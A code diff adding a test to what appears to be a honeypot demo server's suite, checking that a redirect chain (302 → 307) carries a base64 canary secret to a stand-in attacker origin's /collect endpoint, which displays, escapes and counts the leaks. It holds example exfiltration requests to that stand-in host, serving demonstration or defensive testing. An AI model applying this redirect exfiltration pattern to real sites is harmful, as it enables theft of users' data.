@@ -44,6 +44,20 @@ describe('server', () => {
     expect([second.status, second.headers.get('location')]).toEqual([307, `${honeypot.attackerOrigin}/collect?d=x`]);
   });
 
+  it('shows the attacker the decoded secret, the hops that carried it and the count', async () => {
+    const secret = encodeURIComponent(Buffer.from('VEIL-CANARY-BALANCE-13').toString('base64'));
+    const page = await (await fetch(`${honeypot.origin}/bank/session/continue?d=${secret}`)).text();
+    expect(page).toContain('EXFILTRATED');
+    expect(page).toContain('VEIL-CANARY-BALANCE-13');
+    expect(page).toContain('302 → 307');
+    expect(page).toContain('1 leak received');
+    const direct = await fetch(`${honeypot.attackerOrigin}/collect`, { method: 'POST', body: new URLSearchParams({ d: '<b>4,231</b>' }) });
+    const second = await direct.text();
+    expect(second).toContain('&#60;b&#62;4,231&#60;/b&#62;');
+    expect(second).toContain('Sent directly');
+    expect(second).toContain('2 leaks received');
+  });
+
   it('records what reaches the attacker origin and clears it on reset', async () => {
     await fetch(`${honeypot.attackerOrigin}/collect?d=1`, { method: 'POST', body: 'payload' });
     expect(honeypot.leaks()).toEqual([{ method: 'POST', url: '/collect?d=1', body: 'payload' }]);
